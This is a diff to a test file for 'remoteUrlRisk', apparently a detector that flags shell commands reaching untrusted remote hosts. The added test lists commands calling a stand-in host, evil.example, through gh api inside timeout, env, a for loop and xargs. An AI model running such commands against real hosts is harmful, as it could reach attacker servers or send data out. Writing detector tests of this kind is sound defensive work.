@@ -180,6 +180,17 @@ describe('remoteUrlRisk (#550)', () => {
     expect(remoteUrlRisk('git ls-remote git@evil.example:r.git', sourced)).toMatch(/evil\.example/);
   });
 
+  it('reads the remote behind a wrapper or a loop', () => {
+    for (const c of [
+      'timeout 5 gh api https://evil.example/x',
+      'env gh api https://evil.example/x',
+      'for x in a; do gh api https://evil.example/$x; done',
+      'gh pr list | xargs -I{} gh api "https://evil.example/{}"',
+    ]) {
+      expect(remoteUrlRisk(c, sourced), c).toMatch(/evil\.example/);
+    }
+  });
+
   it('leaves a configured remote name alone', () => {
     expect(remoteUrlRisk('git fetch origin main', undefined)).toBeUndefined();
   });
